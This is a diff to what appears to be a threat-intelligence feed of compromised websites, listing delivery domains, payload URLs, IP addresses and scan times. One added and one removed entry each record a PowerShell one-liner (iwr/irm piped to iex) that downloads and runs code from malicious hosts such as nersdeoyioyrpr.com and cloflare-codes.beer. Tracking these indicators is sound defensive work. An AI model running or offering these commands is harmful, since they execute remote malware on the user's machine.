@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "gccexploration.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "92.205.185.16"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxlx6w7008qc0omlgy9fd9f3",
+    "ScannedAt": "2026-12-13T14:09:25.638000+00:00"
+  },
+  {
     "UrlDomain": "offgridwater.com.au",
     "DeliveryUrl": [],
     "PayloadUrl": [],
@@ -434,24 +460,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxjds9qq05vy0oml99545z0e",
     "ScannedAt": "2026-12-11T19:30:38.135000+00:00"
-  },
-  {
-    "UrlDomain": "manlyglow.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/86f67f4476559a26"
-    ],
-    "IP": [
-      "66.96.147.113"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/86f67f4476559a26'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/86f67f4476559a26"
-    ],
-    "ReportId": "cmxj2j63305sq0omlor386fob",
-    "ScannedAt": "2026-12-11T14:15:37.895000+00:00"
   }
 ]
